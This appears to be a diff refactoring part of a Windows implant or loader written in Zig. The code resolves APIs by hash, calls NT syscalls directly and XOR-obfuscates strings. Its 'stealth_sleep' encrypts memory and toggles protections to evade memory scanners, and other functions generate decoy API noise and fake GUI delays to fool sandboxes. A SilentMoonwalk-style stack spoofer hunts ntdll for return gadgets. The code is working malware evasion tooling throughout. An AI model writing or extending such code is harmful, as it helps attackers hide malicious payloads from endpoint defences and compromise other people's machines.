@@ -1,16 +1,15 @@
 const std = @import("std");
 const common = @import("../common.zig");
-const hash = @import("../api/resolver.zig");
-const defs = @import("../api/definitions.zig");
+const resolver = @import("../api/resolver.zig");
+const defs = @import("../definitions/definitions.zig");
 const xor = @import("../storage/crypto.zig");
 const syscalls = @import("../core/syscalls.zig");
 const dbg = common.dbg;
-const windows = common.windows;
 
 var prng_state: u64 = 0x1337BEEF;
 
 fn get_random_u32() u32 {
-    const pGTC: defs.G_TICK = @ptrCast(hash.resolveAPI(hash.H_KERNEL32, hash.H_GETTICKCOUNT64) orelse return 0);
+    const pGTC: defs.KERNEL32.G_TICK = @ptrCast(resolver.resolveAPI(defs.HASHES.H_KERNEL32, defs.HASHES.H_GETTICKCOUNT64) orelse return 0);
     if (prng_state == 0x1337BEEF) prng_state = pGTC();
     prng_state = prng_state *% 6364136223846793005 +% 1;
     return @as(u32, @truncate(prng_state >> 32));
@@ -25,7 +24,7 @@ pub fn sleep_with_jitter(ms: u32, jitter_percent: u8) void {
 
     // NtDelayExecution expects a 64-bit LARGE_INTEGER in 100ns intervals (negative for relative)
     var interval = @as(i64, @intCast(final_ms)) * -10000;
-    _ = syscalls.callSyscall(hash.H_NTDLL, hash.H_NTDELAYEXECUTION, .{ @as(u32, 0), &interval });
+    _ = syscalls.callSyscall(defs.HASHES.H_NTDLL, defs.HASHES.H_NTDELAYEXECUTION, .{ @as(u32, 0), &interval });
 }
 
 /// Encrypts memory, changes permissions, and sleeps to evade memory scanners
@@ -41,7 +40,7 @@ pub fn stealth_sleep(payload: []u8, ms: u32, jitter_percent: u8) void {
     var old_prot: u32 = 0;
     var base_addr = @as(?*anyopaque, @ptrCast(payload.ptr));
     var region_size = payload.len;
-    _ = syscalls.callSyscall(hash.H_NTDLL, hash.H_NTPROTECTVIRTUALMEMORY, .{
+    _ = syscalls.callSyscall(defs.HASHES.H_NTDLL, defs.HASHES.H_NTPROTECTVIRTUALMEMORY, .{
         @as(usize, 0xFFFFFFFFFFFFFFFF),
         &base_addr,
         &region_size,
@@ -63,7 +62,7 @@ pub fn stealth_sleep(payload: []u8, ms: u32, jitter_percent: u8) void {
     var temp_prot: u32 = 0;
     base_addr = @as(?*anyopaque, @ptrCast(payload.ptr));
     region_size = payload.len;
-    _ = syscalls.callSyscall(hash.H_NTDLL, hash.H_NTPROTECTVIRTUALMEMORY, .{
+    _ = syscalls.callSyscall(defs.HASHES.H_NTDLL, defs.HASHES.H_NTPROTECTVIRTUALMEMORY, .{
         @as(usize, 0xFFFFFFFFFFFFFFFF),
         &base_addr,
         &region_size,
@@ -76,21 +75,21 @@ pub fn stealth_sleep(payload: []u8, ms: u32, jitter_percent: u8) void {
 
 pub fn init_app_config() void {
     // 1. Resolve and call common benign APIs to create noise
-    const pGV: *const fn () callconv(common.WINAPI) u32 = @ptrCast(hash.resolveAPI(hash.H_KERNEL32, hash.H_GETVERSION) orelse return);
-    const pGSM: *const fn (i32) callconv(common.WINAPI) i32 = @ptrCast(hash.resolveAPI(hash.H_USER32, hash.H_GETSYSTEMMETRICS) orelse return);
+    const pGV: *const fn () callconv(common.WINAPI) u32 = @ptrCast(resolver.resolveAPI(defs.HASHES.H_KERNEL32, defs.HASHES.H_GETVERSION) orelse return);
+    const pGSM: *const fn (i32) callconv(common.WINAPI) i32 = @ptrCast(resolver.resolveAPI(defs.HASHES.H_USER32, defs.HASHES.H_GETSYSTEMMETRICS) orelse return);
 
     _ = pGV();
     _ = pGSM(0); // SM_CXSCREEN
 
     // 2. Advapi32 noise
-    const pLL: defs.LOAD_LIB = @ptrCast(hash.resolveAPI(hash.H_KERNEL32, hash.additiveHash("LoadLibraryW")) orelse return);
+    const pLL: defs.KERNEL32.LOAD_LIB = @ptrCast(resolver.resolveAPI(defs.HASHES.H_KERNEL32, defs.HASHES.additiveHash("LoadLibraryW")) orelse return);
     var b_adv: [32]u16 = undefined;
     const s_adv = comptime xor.obf_xor(std.unicode.utf8ToUtf16LeStringLiteral("advapi32.dll"), 0x42);
     if (pLL(xor.deobf(s_adv.len, s_adv, 0x42, &b_adv))) |hAdv| {
         _ = hAdv;
-        const pROK: defs.REG_OPEN = @ptrCast(hash.resolveAPI(hash.H_ADVAPI32, hash.H_REGOPENKEYEXW) orelse return);
-        const pRCK: defs.REG_CLOSE = @ptrCast(hash.resolveAPI(hash.H_ADVAPI32, hash.H_REGCLOSEKEY) orelse return);
-        var hKey: ?windows.HANDLE = null;
+        const pROK: defs.ADVAPI32.REG_OPEN = @ptrCast(resolver.resolveAPI(defs.HASHES.H_ADVAPI32, defs.HASHES.H_REGOPENKEYEXW) orelse return);
+        const pRCK: defs.ADVAPI32.REG_CLOSE = @ptrCast(resolver.resolveAPI(defs.HASHES.H_ADVAPI32, defs.HASHES.H_REGCLOSEKEY) orelse return);
+        var hKey: ?common.windows.HANDLE = null;
         var b_reg: [128]u16 = undefined;
         const s_reg = comptime xor.obf_xor(std.unicode.utf8ToUtf16LeStringLiteral("Software\\Microsoft\\Windows\\CurrentVersion"), 0x42);
         if (pROK(@ptrFromInt(0x80000001), xor.deobf(s_reg.len, s_reg, 0x42, &b_reg), 0, 0x20019, @ptrCast(&hKey)) == 0) {
@@ -103,7 +102,7 @@ pub fn init_app_config() void {
     const s_gdi = comptime xor.obf_xor(std.unicode.utf8ToUtf16LeStringLiteral("gdi32.dll"), 0x42);
     if (pLL(xor.deobf(s_gdi.len, s_gdi, 0x42, &b_gdi))) |hGdi| {
         _ = hGdi;
-        const pGSO: defs.GET_STOCK = @ptrCast(hash.resolveAPI(hash.H_GDI32, hash.H_GETSTOCKOBJECT) orelse return);
+        const pGSO: defs.GDI32.GET_STOCK = @ptrCast(resolver.resolveAPI(defs.HASHES.H_GDI32, defs.HASHES.H_GETSTOCKOBJECT) orelse return);
         _ = pGSO(0); // WHITE_BRUSH
     }
 
@@ -116,7 +115,7 @@ pub fn init_app_config() void {
 }
 
 pub fn run_gui_lifecycle() void {
-    const pGTC: defs.G_TICK = @ptrCast(hash.resolveAPI(hash.H_KERNEL32, hash.H_GETTICKCOUNT64) orelse return);
+    const pGTC: defs.KERNEL32.G_TICK = @ptrCast(resolver.resolveAPI(defs.HASHES.H_KERNEL32, defs.HASHES.H_GETTICKCOUNT64) orelse return);
     const start = pGTC();
     dbg("Starting GUI simulation delay...", .{});
     
@@ -145,68 +144,27 @@ pub fn run_decoy_protocol() void {
     std.mem.doNotOptimizeAway(result);
     
     // Sleep or wait for a significant amount of time
-    const pGTC: defs.G_TICK = @ptrCast(hash.resolveAPI(hash.H_KERNEL32, hash.H_GETTICKCOUNT64) orelse return);
+    const pGTC: defs.KERNEL32.G_TICK = @ptrCast(resolver.resolveAPI(defs.HASHES.H_KERNEL32, defs.HASHES.H_GETTICKCOUNT64) orelse return);
     const start = pGTC();
     while (pGTC() - start < 60000) { // Wait for 1 minute
          asm volatile ("nop");
     }
     
     dbg("Decoy cycle finished. Exiting benignly.", .{});
-    const ExitProcess = struct {
-        extern "kernel32" fn ExitProcess(u32) callconv(common.WINAPI) noreturn;
-    }.ExitProcess;
-    ExitProcess(0);
+    const pEP: *const fn (u32) callconv(common.WINAPI) noreturn = @ptrCast(resolver.resolveAPI(defs.HASHES.H_KERNEL32, defs.HASHES.additiveHash("ExitProcess")) orelse return);
+    pEP(0);
 }
 
 // ===================================================================
 // Advanced Stack Spoofer (SilentMoonwalk - Full Integration)
 // ===================================================================
 
-pub const UNWIND_OP_CODES = enum(u8) {
-    UWOP_PUSH_NONVOL = 0,
-    UWOP_ALLOC_LARGE = 1,
-    UWOP_ALLOC_SMALL = 2,
-    UWOP_SET_FPREG = 3,
-    UWOP_SAVE_NONVOL = 4,
-    UWOP_SAVE_NONVOL_FAR = 5,
-    UWOP_SAVE_XMM128 = 8,
-    UWOP_SAVE_XMM128_FAR = 9,
-    UWOP_PUSH_MACHFRAME = 10,
-};
-
-pub const UNWIND_CODE = extern union {
-    struct_1: extern struct {
-        CodeOffset: u8,
-        UnwindOpAndOpInfo: u8,
-    },
-    FrameOffset: u16,
-    pub fn getOpCode(self: UNWIND_CODE) u8 { return self.struct_1.UnwindOpAndOpInfo & 0x0F; }
-    pub fn getOpInfo(self: UNWIND_CODE) u8 { return (self.struct_1.UnwindOpAndOpInfo & 0xF0) >> 4; }
-};
-
-pub const UNWIND_INFO = extern struct {
-    VersionAndFlags: u8,
-    SizeOfProlog: u8,
-    CountOfCodes: u8,
-    FrameRegisterAndOffset: u8,
-    UnwindCode: [1]UNWIND_CODE,
-    pub fn getFlags(self: UNWIND_INFO) u8 { return (self.VersionAndFlags & 0xF8) >> 3; }
-    pub fn getFrameRegister(self: UNWIND_INFO) u8 { return self.FrameRegisterAndOffset & 0x0F; }
-    pub fn getFrameOffset(self: UNWIND_INFO) u8 { return (self.FrameRegisterAndOffset & 0xF0) >> 4; }
-};
-
-pub const IMAGE_RUNTIME_FUNCTION_ENTRY = extern struct {
-    BeginAddress: u32,
-    EndAddress: u32,
-    UnwindInfoAddress: u32,
-};
-
 /// Finds a "Jumper" gadget (add rsp, 20h; ret) in ntdll.
 /// This gadget cleans up the shadow space before returning.
 fn findJumperGadget() usize {
-    const base = @intFromPtr(hash.resolveModule(hash.H_NTDLL) orelse return 0);
-    const dos = @as(*const defs.IMAGE_DOS_HEADER, @ptrFromInt(base));
-    const nt = @as(*const defs.IMAGE_NT_HEADERS64, @ptrFromInt(base + @as(usize, @intCast(dos.e_lfanew))));
+    const base = @intFromPtr(resolver.resolveModule(defs.HASHES.H_NTDLL) orelse return 0);
+    const dos = @as(*const defs.PE.IMAGE_DOS_HEADER, @ptrFromInt(base));
+    const nt = @as(*const defs.PE.IMAGE_NT_HEADERS64, @ptrFromInt(base + @as(usize, @intCast(dos.e_lfanew))));
     
     const start = nt.OptionalHeader.BaseOfCode;
     const size = nt.OptionalHeader.SizeOfCode;
